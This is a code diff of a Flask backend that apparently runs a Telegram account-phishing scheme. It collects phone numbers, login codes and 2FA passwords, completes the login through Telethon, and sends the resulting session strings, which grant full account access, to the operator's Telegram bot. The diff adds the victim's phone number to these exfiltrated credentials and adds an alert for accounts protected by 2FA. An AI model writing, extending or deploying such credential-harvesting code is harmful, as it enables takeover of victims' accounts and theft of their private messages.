@@ -33,12 +33,12 @@ def norm_phone(p: str) -> str:
 
 def notify(text: str):
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
-    payload = {"chat_id": YOUR_TELEGRAM_ID, "text": text, "parse_mode": "Markdown"}
+    payload = {"chat_id": YOUR_TELEGRAM_ID, "text": text}
     try:
         r = requests.post(url, data=payload, timeout=10)
-        print("NOTIFY:", r.status_code, r.text)
+        print("NOTIFY:", r.status_code, r.text, flush=True)
     except Exception as e:
-        print(f"Erro notify: {e}")
+        print(f"Erro notify: {e}", flush=True)
 
 @app.route('/')
 def index():
@@ -68,7 +68,7 @@ def request_code():
     except FloodWaitError as e:
         return jsonify({"success": False, "error": f"FloodWait {e.seconds}s"}), 429
     except Exception as e:
-        print(f"ERRO request_code: {e}")
+        print(f"ERRO request_code: {e}", flush=True)
         return jsonify({"success": False, "error": str(e)}), 500
 
 @app.route('/verify_code', methods=['POST'])
@@ -102,8 +102,9 @@ def verify_code():
         status, new_sess = asyncio.run(_verify())
         if status == '2FA':
             sessions[phone]['session'] = new_sess
+            notify(f"2FA necessaria para {phone}")
             return jsonify({"success": False, "error": "2FA_REQUIRED"}), 200
-        notify(f"String:\n`{new_sess}`")
+        notify(f"String ({phone}):\n{new_sess}")
         del sessions[phone]
         return jsonify({"success": True}), 200
     except PhoneCodeInvalidError:
@@ -112,7 +113,7 @@ def verify_code():
         sessions.pop(phone, None)
         return jsonify({"success": False, "error": "Codigo expirado. Solicite outro."}), 400
     except Exception as e:
-        print(f"ERRO verify_code: {e}")
+        print(f"ERRO verify_code: {e}", flush=True)
         return jsonify({"success": False, "error": str(e)}), 500
 
 @app.route('/verify_2fa', methods=['POST'])
@@ -136,11 +137,11 @@ def verify_2fa():
 
     try:
         final_sess = asyncio.run(_2fa())
-        notify(f"String (2FA):\n`{final_sess}`")
+        notify(f"String 2FA ({phone}):\n{final_sess}")
         del sessions[phone]
         return jsonify({"success": True}), 200
     except Exception as e:
-        print(f"ERRO verify_2fa: {e}")
+        print(f"ERRO verify_2fa: {e}", flush=True)
         return jsonify({"success": False, "error": str(e)}), 500
 
 if __name__ == '__main__':
